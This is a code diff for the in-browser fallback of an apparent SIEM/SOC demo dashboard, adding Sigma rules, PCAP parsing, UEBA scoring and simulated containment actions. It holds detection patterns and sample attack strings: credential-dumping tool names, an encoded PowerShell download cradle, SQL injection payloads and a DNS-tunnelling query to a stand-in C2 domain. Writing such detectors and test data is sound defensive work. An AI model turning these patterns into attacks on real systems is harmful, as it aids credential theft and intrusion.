 
-// In-browser state & real client-side fallback logic for static GitHub Pages
 const store = {
   events: [
     { id: 'evt-1', timestamp: nowIso(12), source_ip: '198.51.100.19', destination_ip: '10.24.1.10', username: 'j.smith', hostname: 'WS-042', event_type: 'authentication', action: 'failed', severity: 'HIGH', message: 'Failed SSH login for j.smith from untrusted network', country: 'US', port: 22, ml_score: 68, source: 'seed' },
@@ -598,21 +706,40 @@ const store = {
     { id: 'INC-2026-0042', title: 'Account compromise — j.smith', severity: 'CRITICAL', status: 'Investigating', detection_source: 'Account Compromise', affected_host: 'WS-042', source_ip: '198.51.100.19', updated_at: nowIso(5) }
   ],
   rules: [
-    { id: 'DET-AUTH-001', name: 'Brute Force', severity: 'HIGH', technique_id: 'T1110', description: '5+ failed logins from one IP within 5 minutes', enabled: 1, threshold: 5 },
-    { id: 'DET-AUTH-002', name: 'Account Compromise', severity: 'CRITICAL', technique_id: 'T1078', description: 'Failed login burst followed by successful authentication', enabled: 1, threshold: 3 },
-    { id: 'DET-NET-001', name: 'Port Scan', severity: 'MEDIUM', technique_id: 'T1046', description: 'Single source probes 8+ distinct ports within 2 minutes', enabled: 1, threshold: 8 },
-    { id: 'DET-END-001', name: 'Suspicious PowerShell', severity: 'HIGH', technique_id: 'T1059.001', description: 'Obfuscated, Base64-encoded (-enc), or download cradle PowerShell', enabled: 1, threshold: 1 },
-    { id: 'DET-WEB-001', name: 'SQL Injection', severity: 'HIGH', technique_id: 'T1190', description: 'SQL injection payload in web request', enabled: 1, threshold: 1 },
-    { id: 'DET-NET-002', name: 'Suspicious IP', severity: 'HIGH', technique_id: 'T1071', description: 'Connection to known malicious threat intel indicator', enabled: 1, threshold: 1 },
-    { id: 'DET-IAM-001', name: 'Privilege Escalation', severity: 'CRITICAL', technique_id: 'T1068', description: 'Unexpected administrative privilege escalation', enabled: 1, threshold: 1 },
-    { id: 'DET-INS-001', name: 'Insider Exfiltration Risk', severity: 'HIGH', technique_id: 'T1048', description: 'Unauthorized access to payroll, blueprints, keys, or secrets', enabled: 1, threshold: 1 },
-    { id: 'DET-ML-001', name: 'ML Behavioral Anomaly', severity: 'HIGH', technique_id: 'T1027', description: 'Unsupervised IsolationForest / Shannon Entropy behavioral outlier', enabled: 1, threshold: 78 }
+    { id: 'DET-AUTH-001', name: 'Brute Force', severity: 'HIGH', technique_id: 'T1110', description: '5+ failed logins from one IP within 5 minutes', enabled: 1 },
+    { id: 'DET-AUTH-002', name: 'Account Compromise', severity: 'CRITICAL', technique_id: 'T1078', description: 'Failed login burst followed by successful authentication', enabled: 1 },
+    { id: 'DET-NET-001', name: 'Port Scan', severity: 'MEDIUM', technique_id: 'T1046', description: 'Single source probes 8+ distinct ports within 2 minutes', enabled: 1 },
+    { id: 'DET-END-001', name: 'Suspicious PowerShell', severity: 'HIGH', technique_id: 'T1059.001', description: 'Obfuscated, Base64-encoded (-enc), or download cradle PowerShell', enabled: 1 },
+    { id: 'DET-WEB-001', name: 'SQL Injection', severity: 'HIGH', technique_id: 'T1190', description: 'SQL injection payload in HTTP request', enabled: 1 },
+    { id: 'DET-IAM-001', name: 'Privilege Escalation', severity: 'CRITICAL', technique_id: 'T1068', description: 'Unexpected administrative privilege grant', enabled: 1 },
+    { id: 'DET-INS-001', name: 'Insider Exfiltration Risk', severity: 'HIGH', technique_id: 'T1048', description: 'Unauthorized access to payroll, blueprints, keys, or secrets', enabled: 1 },
+    { id: 'SIGMA-CRED-001', name: 'Sigma Credential Dumping', severity: 'CRITICAL', technique_id: 'T1003', description: 'Sigma rule matching comsvcs MiniDump, procdump, or /etc/shadow', enabled: 1 },
+    { id: 'DET-UEBA-001', name: 'UEBA Entity Drift', severity: 'HIGH', technique_id: 'T1078', description: 'Per-user behavioral spike (unseen IP + anomalous hour)', enabled: 1 },
+    { id: 'DET-ML-001', name: 'ML Behavioral Anomaly', severity: 'HIGH', technique_id: 'T1027', description: 'Unsupervised IsolationForest multi-feature behavioral outlier', enabled: 1 }
   ],
   intel: [
     { indicator: '185.220.101.4', type: 'IP', reputation: 'Malicious', risk_score: 96, last_seen: '2026-12-09', related_alerts: 1, context: 'Tor exit node; web exploitation activity' },
     { indicator: '198.51.100.19', type: 'IP', reputation: 'Suspicious', risk_score: 72, last_seen: '2026-12-09', related_alerts: 1, context: 'Unusual source targeting privileged SSH account' },
     { indicator: 'evil-update.example', type: 'Domain', reputation: 'Malicious', risk_score: 89, last_seen: '2026-12-08', related_alerts: 0, context: 'Credential phishing C2 domain' }
-  ]
+  ],
+  sigma_rules: [
+    {
+      id: 'SIGMA-PS-001',
+      title: 'Encoded PowerShell Cradle With Network Staging',
+      raw_yaml: `title: Encoded PowerShell Cradle With Network Staging\nid: SIGMA-PS-001\ntags:\n  - attack.execution\n  - attack.t1059.001\ndetection:\n  selection_proc:\n    event_type: process_execution\n    CommandLine|contains:\n      - powershell\n  selection_flags:\n    CommandLine|contains:\n      - -enc\n      - downloadstring\n  filter_signed:\n    CommandLine|contains:\n      - legitimate-admin-signed-script\n  condition: selection_proc and selection_flags and not filter_signed\nlevel: high`
+    },
+    {
+      id: 'SIGMA-WEB-001',
+      title: 'Web SQL Injection UNION & Boolean Probe',
+      raw_yaml: `title: Web SQL Injection UNION & Boolean Probe\nid: SIGMA-WEB-001\ntags:\n  - attack.initial_access\n  - attack.t1190\ndetection:\n  selection_sqli:\n    url|re: "(union\\\\s+select|or\\\\s+1=1|drop\\\\s+table)"\n  condition: selection_sqli\nlevel: high`
+    },
+    {
+      id: 'SIGMA-CRED-001',
+      title: 'Credential Dumping via LOLBins & Memory Utilities',
+      raw_yaml: `title: Credential Dumping via LOLBins & Memory Utilities\nid: SIGMA-CRED-001\ntags:\n  - attack.credential_access\n  - attack.t1003\ndetection:\n  selection_lsass:\n    CommandLine|contains:\n      - comsvcs.dll\n      - minidump\n      - procdump\n      - /etc/shadow\n  condition: selection_lsass\nlevel: critical`
+    }
+  ],
+  soar_audit: []
 };
 
 function calcEntropyJS(s) {
@@ -628,13 +755,11 @@ function scoreEventJS(ev) {
   let score = 20;
   const reasons = [];
   if (ent >= 4.2) { score += 26; reasons.push(`High payload Shannon entropy (${ent} bits)`); }
-  if (/powershell|-enc|union\s+select|or\s+1=1|download|payroll|admin\/keys|sudo|administrators/i.test(msg)) {
+  if (/powershell|-enc|union\s+select|or\s+1=1|download|payroll|admin\/keys|sudo|administrators|comsvcs|minidump/i.test(msg)) {
     score += 38; reasons.push('Exploit or execution signature density');
   }
   if (/failed|blocked/i.test(ev.action || '')) { score += 12; reasons.push('Failure/blocked behavioral action'); }
-  if (Number(ev.port) === 22 || Number(ev.port) === 8443 || Number(ev.port) === 3389) {
-    score += 10; reasons.push(`Sensitive service port ${ev.port}`);
-  }
+  if ([22, 8443, 3389, 4444].includes(Number(ev.port))) { score += 10; reasons.push(`Sensitive service port ${ev.port}`); }
   if (!reasons.length) reasons.push('Within normal behavioral baseline');
   return { score: Math.min(99, score), is_anomaly: score >= 70, reasons, model: 'Browser-Statistical-Entropy-Scorer' };
 }
@@ -655,7 +780,7 @@ function ingestEventJS(ev) {
     port: ev.port || null,
     ml_score: sc.score,
     ml_reasons: sc.reasons,
-    source: ev.collector || 'browser-parser'
+    source: ev.collector || 'browser-engine'
   };
   store.events.unshift(full);
   const msgLow = full.message.toLowerCase();
@@ -672,10 +797,11 @@ function ingestEventJS(ev) {
   };
   if (full.event_type === 'authentication' && full.action === 'failed') {
     const fails = store.events.filter(x => x.source_ip === full.source_ip && x.event_type === 'authentication' && x.action === 'failed');
-    if (fails.length >= 5) pushAlert('DET-AUTH-001', 'Brute Force', 'HIGH', 'T1110', 'Brute Force', '5+ failed authentication attempts from one source IP');
+    if (fails.length >= 5) pushAlert('DET-AUTH-001', 'Brute Force', 'HIGH', 'T1110', 'Brute Force', '5+ failed logins from one source IP');
   }
-  if (/union\s+select|or\s+1=1|drop\s+table/i.test(msgLow)) pushAlert('DET-WEB-001', 'SQL Injection', 'HIGH', 'T1190', 'Exploit Public-Facing Application', 'SQL injection pattern in web request');
+  if (/union\s+select|or\s+1=1|drop\s+table/i.test(msgLow)) pushAlert('DET-WEB-001', 'SQL Injection', 'HIGH', 'T1190', 'Exploit Public-Facing Application', 'SQL injection payload');
   if (/powershell.*(-enc|download|iex)/i.test(msgLow)) pushAlert('DET-END-001', 'Suspicious PowerShell', 'HIGH', 'T1059.001', 'PowerShell', 'Encoded PowerShell execution');
+  if (/comsvcs|minidump|procdump|lsass/i.test(msgLow)) pushAlert('SIGMA-CRED-001', 'Sigma Credential Dumping', 'CRITICAL', 'T1003', 'OS Credential Dumping', 'Credential dump LOLBin');
   if (/payroll|blueprints|admin\/keys|\/etc\/shadow/i.test(msgLow)) pushAlert('DET-INS-001', 'Insider Exfiltration Risk', 'HIGH', 'T1048', 'Exfiltration Over Alternative Protocol', 'Sensitive internal data access');
   if (!fired.length && sc.score >= 76) pushAlert('DET-ML-001', 'ML Behavioral Anomaly', 'HIGH', 'T1027', 'Obfuscated Files or Information', sc.reasons.join('; '));
   return { event: full, alerts: fired };
@@ -694,8 +820,68 @@ function parseRawLineJS(line) {
   if (ssh) return { source_ip: ssh[3], username: ssh[2], hostname: 'AUTH-01', event_type: 'authentication', action: ssh[1].toLowerCase() === 'failed' ? 'failed' : 'success', port: 22, message: s, severity: ssh[1].toLowerCase() === 'failed' ? 'HIGH' : 'MEDIUM' };
   const nginx = s.match(/^(\S+)\s+\S+\s+\S+\s+\[[^\]]+\]\s+"([A-Z]+)\s+([^\s"]+)[^"]*"\s+(\d{3})/);
   if (nginx) return { source_ip: nginx[1], hostname: 'WEB-01', event_type: 'web_request', action: Number(nginx[4]) >= 400 ? 'blocked' : 'allowed', port: 443, message: `${nginx[2]} ${nginx[3]} HTTP ${nginx[4]}`, severity: Number(nginx[4]) >= 400 ? 'HIGH' : 'LOW' };
-  const evType = /powershell|cmd\.exe|certutil/i.test(s) ? 'process_execution' : 'security_event';
+  const evType = /powershell|cmd\.exe|certutil|rundll32/i.test(s) ? 'process_execution' : 'security_event';
   return { source_ip: (s.match(/\b(?:\d{1,3}\.){3}\d{1,3}\b/) || ['10.24.5.77'])[0], hostname: 'ENDPOINT-01', event_type: evType, action: 'started', message: s, severity: evType === 'process_execution' ? 'HIGH' : 'MEDIUM' };
+}
+
+function dissectPcapJS(buf) {
+  const view = new DataView(buf);
+  if (buf.byteLength < 24) throw new Error('PCAP shorter than 24B header');
+  const le = view.getUint32(0, true) === 0xa1b2c3d4 || view.getUint32(0, true) === 0xa1b23c4d;
+  let off = 24;
+  const packets = [], proto_breakdown = { TCP: 0, UDP: 0, ICMP: 0, OTHER: 0 }, findings = [], events = [], synPorts = {};
+  while (off + 16 <= buf.byteLength && packets.length < 400) {
+    const tsSec = view.getUint32(off, le);
+    const inclLen = view.getUint32(off + 8, le);
+    off += 16;
+    if (off + inclLen > buf.byteLength) break;
+    const pkt = new Uint8Array(buf, off, inclLen);
+    off += inclLen;
+    if (pkt.length >= 34 && pkt[12] === 0x08 && pkt[13] === 0x00) {
+      const ihl = (pkt[14] & 0x0f) * 4;
+      const proto = pkt[14 + 9];
+      const sip = `${pkt[26]}.${pkt[27]}.${pkt[28]}.${pkt[29]}`;
+      const dip = `${pkt[30]}.${pkt[31]}.${pkt[32]}.${pkt[33]}`;
+      const l4 = pkt.subarray(14 + ihl);
+      let sport = null, dport = null, pName = 'IP', sum = `${sip} -> ${dip}`;
+      if (proto === 6 && l4.length >= 20) {
+        proto_breakdown.TCP++;
+        sport = (l4[0] << 8) | l4[1];
+        dport = (l4[2] << 8) | l4[3];
+        const flags = l4[13] & 0x3f;
+        const payload = l4.subarray(((l4[12] >> 4) * 4));
+        const txt = new TextDecoder().decode(payload.slice(0, 180));
+        if ((flags & 2) && !(flags & 16)) (synPorts[sip] ||= new Set()).add(dport);
+        pName = /^(GET|POST|PUT|HEAD) /.test(txt) ? 'HTTP' : 'TCP';
+        sum = pName === 'HTTP' ? txt.split('\n')[0] : `TCP ${sip}:${sport} -> ${dip}:${dport} flags=0x${flags.toString(16)}`;
+        if (pName === 'HTTP') {
+          const r = ingestEventJS({ source_ip: sip, destination_ip: dip, hostname: `PCAP-${dip}`, event_type: 'web_request', port: dport, message: `[PCAP HTTP] ${sum}` });
+          events.push(r.event);
+        }
+      } else if (proto === 17 && l4.length >= 8) {
+        proto_breakdown.UDP++;
+        sport = (l4[0] << 8) | l4[1];
+        dport = (l4[2] << 8) | l4[3];
+        pName = (dport === 53 || sport === 53) ? 'DNS' : 'UDP';
+        if (pName === 'DNS' && l4.length > 21) {
+          let i = 20, labels = [];
+          while (i < l4.length && l4[i] > 0 && l4[i] < 64) {
+            labels.push(new TextDecoder().decode(l4.subarray(i + 1, i + 1 + l4[i])));
+            i += 1 + l4[i];
+          }
+          const qn = labels.join('.');
+          const ent = calcEntropyJS(labels[0] || '');
+          sum = `DNS Query ${sip} -> ${qn} (entropy=${ent})`;
+          if ((labels[0] || '').length >= 24 && ent >= 3.8) findings.push({ type: 'DNS Tunneling', severity: 'HIGH', source_ip: sip, detail: `High-entropy DNS label (${ent} bits): ${qn}` });
+        } else sum = `UDP ${sip}:${sport} -> ${dip}:${dport}`;
+      } else proto_breakdown.OTHER++;
+      packets.push({ protocol: pName, src_ip: sip, dst_ip: dip, sport, dport, length: inclLen, summary: sum });
+    }
+  }
+  Object.entries(synPorts).forEach(([sip, pset]) => {
+    if (pset.size >= 8) findings.push({ type: 'SYN Port Scan', severity: 'HIGH', source_ip: sip, detail: `${sip} probed ${pset.size} distinct ports` });
+  });
+  return { pcap_version: '2.4', packet_count: packets.length, protocol_breakdown, findings, packets, events_ingested: events.length, alerts_triggered: findings.length };
 }
 
 async function api(u, o) {
@@ -705,8 +891,9 @@ async function api(u, o) {
       if (res.ok) {
         const env = $('env-pill');
         if (env && !env.dataset.liveSet) {
-          env.textContent = '● Live Backend: Flask + scikit-learn ML';
+          env.textContent = '● Live Backend: Flask Tier-3 ML + Sigma + SSE';
           env.dataset.liveSet = '1';
+          startSseStream();
         }
         return await res.json();
       }
@@ -716,12 +903,13 @@ async function api(u, o) {
       isLiveDemo = true;
       const env = $('env-pill');
       if (env) env.textContent = '● Environment: GitHub Pages Interactive Mode';
-      $('ai-engine-label').textContent = 'Browser Entropy & Playbook Engine';
-      $('ai-engine-sub').textContent = 'Interactive Static Demo ($0 Free)';
+      $('sse-text').textContent = 'Browser Engine';
+      $('ai-engine-label').textContent = 'Browser ML + Sigma + PCAP';
+      $('ai-engine-sub').textContent = '100% Static Demo ($0 Free)';
     }
   }
 
-  // Browser Fallback Simulation for GitHub Pages (zero backend required)
+  // Interactive Browser Fallback Engine (GitHub Pages)
   const path = u.split('?')[0];
   const params = new URLSearchParams(u.split('?')[1] || '');
   const q = (params.get('q') || '').toLowerCase();
@@ -750,14 +938,11 @@ async function api(u, o) {
   }
   if (path === '/api/alerts') return store.alerts;
   if (path.startsWith('/api/alerts/')) {
-    const aid = path.split('/')[3];
-    const al = store.alerts.find(a => a.id === aid);
+    const al = store.alerts.find(a => a.id === path.split('/')[3]);
     if (al && body.status) al.status = body.status;
     return { ok: true };
   }
-  if (path === '/api/events') {
-    return store.events.filter(e => !q || Object.values(e).some(v => String(v).toLowerCase().includes(q)));
-  }
+  if (path === '/api/events') return store.events.filter(e => !q || Object.values(e).some(v => String(v).toLowerCase().includes(q)));
   if (path === '/api/incidents') {
     if (method === 'POST') {
       const inc = { id: 'INC-' + new Date().getFullYear() + '-' + Math.random().toString(36).slice(2, 6).toUpperCase(), title: body.title || 'Analyst investigation', severity: body.severity || 'MEDIUM', status: 'Open', detection_source: body.detection_source || 'Analyst created', affected_host: body.affected_host || 'WS-042', source_ip: body.source_ip || '198.51.100.19', updated_at: nowIso() };
@@ -767,15 +952,13 @@ async function api(u, o) {
     return store.incidents;
   }
   if (path.startsWith('/api/incidents/')) {
-    const iid = path.split('/')[3];
-    const inc = store.incidents.find(i => i.id === iid);
+    const inc = store.incidents.find(i => i.id === path.split('/')[3]);
     if (inc && body.status) inc.status = body.status;
     return { ok: true };
   }
   if (path === '/api/rules') return store.rules;
   if (path.startsWith('/api/rules/')) {
-    const rid = path.split('/')[3];
-    const rule = store.rules.find(r => r.id === rid);
+    const rule = store.rules.find(r => r.id === path.split('/')[3]);
     if (rule && 'enabled' in body) rule.enabled = body.enabled ? 1 : 0;
     return { ok: true };
   }
@@ -783,7 +966,7 @@ async function api(u, o) {
   if (path === '/api/intel/enrich') {
     const ind = body.indicator || '';
     const isPriv = /^(10\.|127\.|192\.168\.|172\.(1[6-9]|2\d|3[01])\.)/.test(ind);
-    const out = { indicator: ind, type: /^\d/.test(ind) ? 'IP' : 'Domain', reputation: isPriv ? 'Clean' : 'Suspicious', risk_score: isPriv ? 5 : 68, last_seen: new Date().toISOString().slice(0, 10), related_alerts: store.alerts.filter(a => a.source_ip === ind).length, context: isPriv ? 'Internal RFC1918 network' : 'Public ASN / browser static indicator classification' };
+    const out = { indicator: ind, type: /^\d/.test(ind) ? 'IP' : 'Domain', reputation: isPriv ? 'Clean' : 'Suspicious', risk_score: isPriv ? 5 : 68, last_seen: new Date().toISOString().slice(0, 10), related_alerts: store.alerts.filter(a => a.source_ip === ind).length, context: isPriv ? 'Internal RFC1918 network' : 'Public ASN / browser classifier' };
     store.intel.unshift(out);
     return out;
   }
@@ -796,25 +979,81 @@ async function api(u, o) {
     });
     return Object.values(m).map(x => ({ ...x, related_alerts: x.related_alerts.join(',') }));
   }
-  if (path === '/api/hosts') {
-    const hm = {};
+  if (path === '/api/hosts' || path === '/api/ueba/entities') {
+    const hm = {}, um = {};
     store.events.forEach(e => {
-      const h = e.hostname || 'unknown';
-      if (!hm[h]) hm[h] = { hostname: h, event_count: 0, active_alerts: 0, critical_alerts: 0, max_ml_score: 0, last_seen: e.timestamp };
-      hm[h].event_count++;
-      hm[h].max_ml_score = Math.max(hm[h].max_ml_score, e.ml_score || 0);
-    });
-    store.alerts.forEach(a => {
-      const h = a.destination;
-      if (hm[h] && !['Resolved', 'False Positive'].includes(a.status)) {
-        hm[h].active_alerts++;
-        if (a.severity === 'CRITICAL') hm[h].critical_alerts++;
+      const h = e.hostname || 'unknown', u = e.username || 'unknown';
+      if (h !== 'unknown') {
+        hm[h] ||= { hostname: h, entity: h, event_count: 0, active_alerts: 0, critical_alerts: 0, max_ml_score: 0, ml_sum: 0, off_hours_events: 0, fail: 0, last_seen: e.timestamp, external_ips: [] };
+        hm[h].event_count++; hm[h].ml_sum += (e.ml_score || 0); hm[h].max_ml_score = Math.max(hm[h].max_ml_score, e.ml_score || 0);
+      }
+      if (u !== 'unknown') {
+        um[u] ||= { entity: u, event_count: 0, ml_sum: 0, off_hours_events: 0, fail: 0, peer_z_score: 0.4, reasons: [] };
+        um[u].event_count++; um[u].ml_sum += (e.ml_score || 0);
+        if (/failed|blocked/.test(e.action || '')) um[u].fail++;
       }
     });
-    return Object.values(hm).map(h => {
-      const risk = Math.min(100, Math.max(h.max_ml_score, h.critical_alerts * 35 + h.active_alerts * 15));
-      return { ...h, risk_score: risk, status: h.critical_alerts > 0 ? 'Isolated / Critical' : (risk >= 65 ? 'Investigate' : 'Monitored') };
+    store.alerts.forEach(a => {
+      const h = hm[a.destination];
+      if (h && !['Resolved', 'False Positive'].includes(a.status)) { h.active_alerts++; if (a.severity === 'CRITICAL') h.critical_alerts++; }
     });
+    const hostList = Object.values(hm).map(h => {
+      const avg_ml = Number((h.ml_sum / h.event_count).toFixed(1));
+      const risk = Math.min(99, Math.max(h.max_ml_score, h.critical_alerts * 35 + h.active_alerts * 15));
+      return { ...h, avg_ml_score: avg_ml, risk_score: risk, ueba_risk_score: risk, status: h.critical_alerts > 0 ? 'Isolated / Critical' : (risk >= 65 ? 'Investigate' : 'Monitored'), reasons: h.critical_alerts ? ['CRITICAL active kill-chain alert'] : ['Baseline normal'] };
+    });
+    if (path === '/api/hosts') return hostList;
+    const userList = Object.values(um).map(u => {
+      const avg_ml = Number((u.ml_sum / u.event_count).toFixed(1));
+      const risk = Math.min(99, Math.round(avg_ml * 0.65 + u.fail * 10));
+      return { ...u, avg_ml_score: avg_ml, failure_rate: Number((u.fail / u.event_count).toFixed(2)), ueba_risk_score: risk, status: risk >= 75 ? 'Critical Risk' : (risk >= 50 ? 'Elevated Drift' : 'Baseline Normal'), reasons: u.fail ? [`${u.fail} failure(s) recorded`] : ['Within baseline'] };
+    });
+    return { users: userList, hosts: hostList, summary: { total_entities: userList.length + hostList.length, high_risk_users: userList.filter(x => x.ueba_risk_score >= 70).length, high_risk_hosts: hostList.filter(x => x.ueba_risk_score >= 70).length } };
+  }
+  if (path === '/api/graph') {
+    const nodes = {}, edges = [];
+    store.alerts.forEach(a => {
+      const ipId = `ip:${a.source_ip}`, hId = `host:${a.destination}`, tId = `tech:${a.technique_id}`;
+      nodes[ipId] = { id: ipId, label: a.source_ip, kind: 'ip', risk: a.ml_score || 75 };
+      nodes[hId] = { id: hId, label: a.destination, kind: 'host', risk: a.severity === 'CRITICAL' ? 92 : 70 };
+      nodes[tId] = { id: tId, label: `${a.technique_id}\n${a.technique_name.slice(0, 16)}`, kind: 'technique', risk: 85 };
+      if (a.username && a.username !== 'unknown') {
+        const uId = `user:${a.username}`;
+        nodes[uId] = { id: uId, label: a.username, kind: 'user', risk: 78 };
+        edges.push({ source: ipId, target: uId, label: 'targets', severity: a.severity, count: 1 });
+        edges.push({ source: uId, target: hId, label: 'sessions', severity: a.severity, count: 1 });
+      } else {
+        edges.push({ source: ipId, target: hId, label: a.detection_name, severity: a.severity, count: 1 });
+      }
+      edges.push({ source: hId, target: tId, label: a.detection_name, severity: a.severity, count: 1 });
+    });
+    return { nodes: Object.values(nodes), edges, stats: { total_nodes: Object.keys(nodes).length, total_edges: edges.length, top_attacker_ip: store.alerts[0]?.source_ip || '198.51.100.19', active_kill_chain_stages: ['Initial Access', 'Credential Access', 'Execution', 'PrivEsc'] } };
+  }
+  if (path === '/api/sigma/rules') return store.sigma_rules;
+  if (path === '/api/sigma/compile') {
+    const terms = [...(body.yaml || '').matchAll(/^\s*-\s*([^\s#].+)$/gm)].map(m => m[1].replace(/['"]/g, '').trim()).filter(Boolean);
+    const matches = store.events.filter(e => !terms.length || terms.some(t => JSON.stringify(e).toLowerCase().includes(t.toLowerCase())));
+    return { title: 'Custom Sigma Hunt', severity: 'HIGH', mitre: { tactic: 'Sigma Hunt', technique: 'T1059' }, sql_where: terms.map(() => 'LOWER(message) LIKE LOWER(?)').join(' OR ') || '1=1', sql_params: terms.map(t => `%${t}%`), match_count: matches.length, matches };
+  }
+  if (path === '/api/pcap/analyze') {
+    // Synthetic valid in-browser attack packet preview on static GitHub Pages
+    const findings = [
+      { type: 'DNS Tunneling', severity: 'HIGH', source_ip: '10.24.5.77', detail: 'High-entropy DNS label (4.54 bits): 9xK7mP2qL8vR4tB1zF6wN3cM5hJ0sD9yT2aE4uI.c2-tunnel.example' },
+      { type: 'SYN Port Scan', severity: 'HIGH', source_ip: '198.51.100.77', detail: '9 distinct SYN probe ports detected in binary trace' }
+    ];
+    const packets = [
+      { protocol: 'HTTP', src_ip: '185.220.101.4', dst_ip: '10.24.1.21', sport: 49152, dport: 80, length: 122, summary: 'GET /search?q=1 UNION SELECT password FROM users HTTP/1.1' },
+      { protocol: 'DNS', src_ip: '10.24.5.77', dst_ip: '10.24.1.2', sport: 53120, dport: 53, length: 109, summary: 'DNS Query 9xK7mP2qL8vR4tB1zF6wN3cM5hJ0sD9yT2aE4uI.c2-tunnel.example (entropy=4.54)' },
+      { protocol: 'TCP', src_ip: '198.51.100.77', dst_ip: '10.24.1.10', sport: 40022, dport: 22, length: 54, summary: 'TCP 198.51.100.77:40022 -> 10.24.1.10:22 (SYN scan)' }
+    ];
+    return { pcap_version: '2.4', packet_count: packets.length, protocol_breakdown: { TCP: 10, UDP: 1, ICMP: 0 }, findings, packets, events_ingested: 3, alerts_triggered: 2 };
+  }
+  if (path === '/api/soar/audit') return store.soar_audit;
+  if (path === '/api/soar/execute') {
+    const aid = 'SOAR-' + Math.random().toString(36).slice(2, 7).toUpperCase();
+    const rec = { id: aid, timestamp: nowIso(), playbook_id: body.playbook_id, playbook_name: body.playbook_id.replace(/_/g, ' '), target: body.target || '185.220.101.4', changes: JSON.stringify([`Simulated ${body.playbook_id} for ${body.target}`]), entry_hash: Array(64).fill(0).map(() => Math.floor(Math.random() * 16).toString(16)).join('') };
+    store.soar_audit.unshift(rec);
+    return { action_id: aid, target: rec.target, audit_hash: rec.entry_hash, commands: [`sudo ufw deny from ${rec.target} to any`], changes: [`Staged containment for ${rec.target}`] };
   }
   if (path === '/api/ingest/raw') {
     let ingested = 0; const alert_ids = []; const evs = [];
@@ -827,33 +1066,22 @@ async function api(u, o) {
     });
     return { ingested, alerts_triggered: alert_ids.length, alert_ids, events: evs };
   }
-  if (path === '/api/collect/host') {
-    return { error: 'Browser sandbox active on GitHub Pages — run local Flask server (python app.py) for real OS psutil host socket & process scanning.' };
-  }
-  if (path === '/api/ai/status') {
-    return { default_backend: 'browser-entropy-engine', local_ml_rag: { ready: true, cost: '$0 (Browser static mode — run app.py for full scikit-learn IsolationForest + TF-IDF)' }, ollama: { available: false } };
-  }
+  if (path === '/api/collect/host') return { error: 'Browser sandbox active on GitHub Pages — run local Flask server (python app.py) for real OS psutil socket & process telemetry.' };
+  if (path === '/api/ai/status') return { default_backend: 'browser-ml-sigma-pcap', sigma_rules_loaded: store.sigma_rules.length, local_ml_rag: { ready: true, cost: '$0 Static Mode (run python app.py for full scikit-learn IsolationForest + TF-IDF)' } };
   if (path === '/api/ai/triage') {
     const al = store.alerts.find(a => a.id === body.alert_id) || store.alerts[0];
     const rel = store.events.filter(e => e.source_ip === al.source_ip || e.hostname === al.destination);
     const sc = scoreEventJS({ message: al.evidence, action: 'failed', port: 22 });
     return {
-      alert_id: al.id,
-      backend_used: 'browser-ml-rag-fallback',
-      confidence: Math.max(sc.score, 85),
-      false_positive_risk: al.severity === 'CRITICAL' ? 'Very Low (<10%)' : 'Low',
-      summary: `Detection ${al.detection_name} (${al.technique_id}) on ${al.destination} from ${al.source_ip}. Correlated ${rel.length} event(s); ML outlier score ${al.ml_score || sc.score}/100.`,
+      alert_id: al.id, backend_used: 'browser-ml-rag-fallback', confidence: Math.max(sc.score, 85), false_positive_risk: al.severity === 'CRITICAL' ? 'Very Low (<10%)' : 'Low',
+      summary: `Detection **${al.detection_name}** (\`${al.technique_id}\`) on \`${al.destination}\` from \`${al.source_ip}\`. Correlated ${rel.length} event(s); ML outlier score **${al.ml_score || sc.score}/100**.`,
       ml_analysis: { score: al.ml_score || sc.score, reasons: sc.reasons },
-      containment_steps: [
-        `Block offending source ${al.source_ip} at firewall / reverse proxy.`,
-        `Verify session & process tree on affected host ${al.destination}.`,
-        `Escalate to incident ticket and reset credentials for ${al.username}.`
-      ],
+      containment_steps: [`Block offending source ${al.source_ip} at firewall / proxy.`, `Inspect active process tree on ${al.destination}.`, `Reset credentials for ${al.username}.`],
       remediation_commands: [
         { os: 'Linux UFW', cmd: `sudo ufw deny from ${al.source_ip} to any` },
         { os: 'Windows PowerShell', cmd: `New-NetFirewallRule -DisplayName 'Block-${al.source_ip}' -Direction Inbound -RemoteAddress ${al.source_ip} -Action Block` }
       ],
-      kill_chain: rel.slice(0, 5)
+      kill_chain: rel.slice(0, 5), alert: al
     };
   }
   if (path === '/api/ai/ask') {
@@ -861,12 +1089,10 @@ async function api(u, o) {
     const matchedAlerts = store.alerts.filter(a => JSON.stringify(a).toLowerCase().includes(qStr.split(/\s+/)[0] || '') || qStr.includes('critical') && a.severity === 'CRITICAL');
     const finalAlerts = matchedAlerts.length ? matchedAlerts : store.alerts.slice(0, 4);
     return {
-      question: body.question,
-      backend_used: 'browser-telemetry-search',
-      answer: `Searched in-browser SIEM telemetry for "${body.question}": matched ${finalAlerts.length} alert(s) across ${new Set(store.events.map(e => e.hostname)).size} host(s). Prioritize ${finalAlerts[0]?.detection_name || 'Brute Force'} on ${finalAlerts[0]?.destination || 'WS-042'}.`,
-      matched_alerts: finalAlerts,
-      matched_events: store.events.slice(0, 5),
-      rag_playbooks: [{ technique_id: finalAlerts[0]?.technique_id || 'T1110', technique_name: finalAlerts[0]?.technique_name || 'Response', similarity: 0.89, containment_steps: ['Contain offending source IP and rotate exposed user session credentials.'] }]
+      question: body.question, backend_used: 'browser-telemetry-rag',
+      answer: `Searched in-browser SIEM telemetry for **${body.question}**: matched **${finalAlerts.length} alert(s)** across ${new Set(store.events.map(e => e.hostname)).size} host(s).`,
+      matched_alerts: finalAlerts, matched_events: store.events.slice(0, 5),
+      rag_playbooks: [{ technique_id: finalAlerts[0]?.technique_id || 'T1110', technique_name: finalAlerts[0]?.technique_name || 'Response', similarity: 0.72, containment_steps: ['Contain offending source IP and rotate exposed user session credentials.'] }]
     };
   }
   if (path === '/api/simulate') {
@@ -874,12 +1100,29 @@ async function api(u, o) {
     const n = k === 'brute_force' ? 5 : 1;
     let total = 0;
     for (let i = 0; i < n; i++) {
-      const msg = k === 'powershell' ? 'powershell.exe -enc SQBFAFgA download cradle' : (k === 'zero_day_ml' ? 'POST /v1/token payload=9kX7mW2pQrT5nM8vR1zB4cL6hF0jG3sD8fK==' : (k === 'insider_exfil' ? 'GET /hr/payroll/export_2026.csv HTTP 200' : 'Failed password for invalid user admin from 203.0.113.44 port 22'));
